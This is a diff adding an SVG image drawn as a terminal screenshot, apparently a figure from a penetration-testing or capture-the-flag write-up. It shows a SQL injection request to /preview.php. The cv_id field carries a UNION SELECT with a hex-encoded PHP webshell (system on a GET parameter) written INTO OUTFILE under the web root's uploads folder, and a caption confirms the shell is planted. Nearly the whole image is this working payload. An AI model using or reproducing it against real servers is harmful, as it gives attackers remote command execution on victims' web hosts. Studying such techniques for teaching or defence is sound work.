@@ -1,0 +1,14 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="1200" height="720" viewBox="0 0 1200 720">
+  <rect width="1200" height="720" fill="#111827"/>
+  <rect x="70" y="70" width="1060" height="580" rx="14" fill="#020617" stroke="#334155"/>
+  <rect x="70" y="70" width="1060" height="48" rx="14" fill="#1f2937"/>
+  <text x="100" y="102" fill="#cbd5e1" font-family="Consolas, monospace" font-size="20">curl - SQLi to INTO OUTFILE</text>
+  <text x="100" y="160" fill="#e5e7eb" font-family="Consolas, monospace" font-size="21">POST /preview.php</text>
+  <text x="100" y="200" fill="#93c5fd" font-family="Consolas, monospace" font-size="21">Cookie: PHPSESSID=&lt;ADMIN_SESSION&gt;</text>
+  <text x="100" y="250" fill="#fbbf24" font-family="Consolas, monospace" font-size="20">cv_id=0 UNION SELECT 1,1,0x3c3f7068702073797374656d28245f4745545b2763275d293b3f3e,</text>
+  <text x="100" y="285" fill="#fbbf24" font-family="Consolas, monospace" font-size="20">4,5,6,7,8,9 INTO OUTFILE '/var/www/html/uploads/shell2.php'-- -</text>
+  <rect x="100" y="350" width="930" height="120" rx="10" fill="#132235" stroke="#38bdf8"/>
+  <text x="130" y="395" fill="#e0f2fe" font-family="Arial" font-size="23" font-weight="700">Result</text>
+  <text x="130" y="435" fill="#dbeafe" font-family="Arial" font-size="21">A PHP webshell is written into /uploads/shell2.php.</text>
+</svg>
+
